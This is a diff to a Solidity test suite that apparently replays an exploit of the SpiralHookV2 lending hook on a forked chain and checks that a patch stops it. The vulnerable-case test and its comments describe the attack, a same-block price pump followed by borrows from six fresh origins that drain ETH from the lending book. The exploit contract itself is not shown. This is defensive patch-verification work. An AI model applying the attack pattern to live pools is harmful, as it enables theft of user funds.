@@ -11,9 +11,11 @@ import {SpiralExploiter, IPoolManager, IERC20, ISpiralHookV2} from "./SpiralHook
 // SwapInSameBlock() when the pool was swapped earlier in the same block. The per-origin
 // lastSwapBlockOf fence is left as it was.
 //
-// patch/runtime/<address>.hex is the patched source (patch/src/...) compiled by crypto-training's
-// scripts/build-poc-patch.mjs, immutables carried over; it is the code the EVM Playground runs in
-// "Patched" mode.
+// patch/runtime/<address>.hex is the patched source (patch/src/...) compiled by patch/build-runtime.py
+// with the verified contract's settings and its linked SpiralLibV2, immutables carried over from the
+// deployed code (the script first checks that the unpatched source reproduces the deployed runtime).
+// The exploit contract's CREATE address holds a little mainnet ETH on the fork, so ETH is measured as
+// a balance delta.
 //
 // Run offline: _shared/run_poc.sh 2026-09-SpiralHookV2_exp -vv
 
@@ -72,6 +74,7 @@ contract SpiralHookV2PatchTest is Test {
     /// Control: on the original hook the six fresh origins pull 64.707 ETH (10.707 ETH net of the pump).
     function test_vulnerable_sixOriginsDrainLendingBook() public {
         uint256 bought = _pump();
+        uint256 balBefore = address(exploiter).balance;
         uint256 total;
         for (uint256 i = 0; i < 6; i++) {
             address eoa = _borrower(i);
@@ -82,7 +85,7 @@ contract SpiralHookV2PatchTest is Test {
         emit log_named_decimal_uint("vulnerable: SPIRAL bought by the pump", bought, 18);
         emit log_named_decimal_uint("vulnerable: ETH pulled by 6 borrows", total, 18);
         emit log_named_decimal_int("vulnerable: net profit", int256(total) - int256(PUMP_ETH), 18);
-        assertEq(address(exploiter).balance, total, "borrowed ETH reached the attack contract");
+        assertEq(address(exploiter).balance - balBefore, total, "borrowed ETH reached the attack contract");
         assertGt(total, PUMP_ETH + 10 ether, "the pump pays for itself");
     }
 
@@ -90,6 +93,7 @@ contract SpiralHookV2PatchTest is Test {
     function test_patched_exploitBlocked() public {
         _applyPatch();
         uint256 bought = _pump();
+        uint256 balBefore = address(exploiter).balance;
         uint256 pmEthBefore = address(PM).balance;
         uint256 debtBefore = HOOKX.totalOutstandingDebt();
         uint256 collBefore = HOOKX.totalCollateralLocked();
@@ -103,8 +107,8 @@ contract SpiralHookV2PatchTest is Test {
         }
 
         emit log_named_decimal_uint("patched: SPIRAL bought by the pump", bought, 18);
-        emit log_named_decimal_uint("patched: ETH received by the attack contract", address(exploiter).balance, 18);
-        assertEq(address(exploiter).balance, 0, "no ETH borrowed");
+        emit log_named_decimal_uint("patched: ETH received by the attack contract", address(exploiter).balance - balBefore, 18);
+        assertEq(address(exploiter).balance, balBefore, "no ETH borrowed");
         assertEq(SPIRAL.balanceOf(address(exploiter)), bought, "collateral never left the attacker");
         assertEq(address(PM).balance, pmEthBefore, "no ETH left the pool's liquidity bands");
         assertEq(HOOKX.totalOutstandingDebt(), debtBefore, "no debt booked");
@@ -156,12 +160,19 @@ contract SpiralHookV2PatchTest is Test {
     }
 
     /// Patched: a hook-internal buy (spiralLongFromEth, which skips afterSwap) also fences borrows.
+    /// anvil_state.json only holds the storage the PoC touched, so lpMinSqrtPriceX96 (slot 11, the
+    /// INIT_BUY swap's price limit) reads 0 and every long reverts PriceLimitOutOfBounds; set it to the
+    /// lowest valid V4 limit so the long can run. (On the original code the same long followed by this
+    /// borrow pays 0.97 ETH for 10,000 SPIRAL instead of 0.44: the long pumps the spot too.)
     function test_patched_internalSwapAlsoFencesBorrow() public {
         _applyPatch();
+        vm.store(address(HOOK), bytes32(uint256(11)), bytes32(uint256(4295128740))); // MIN_SQRT_PRICE + 1
+        uint256 debtBefore = HOOKX.totalOutstandingDebt();
         address longer = makeAddr("longer");
         vm.deal(longer, 5 ether);
         vm.prank(longer, longer);
-        HOOKX.spiralLongFromEth{value: 5 ether}(20_000, 0); // 2x long: the hook buys SPIRAL itself
+        HOOKX.spiralLongFromEth{value: 5 ether}(15_000, 0); // 1.5x long: the hook buys SPIRAL itself
+        assertGt(HOOKX.totalOutstandingDebt(), debtBefore, "the leveraged long opened");
 
         address user = makeAddr("borrowerAfterLong");
         deal(address(SPIRAL), user, 10_000e18);
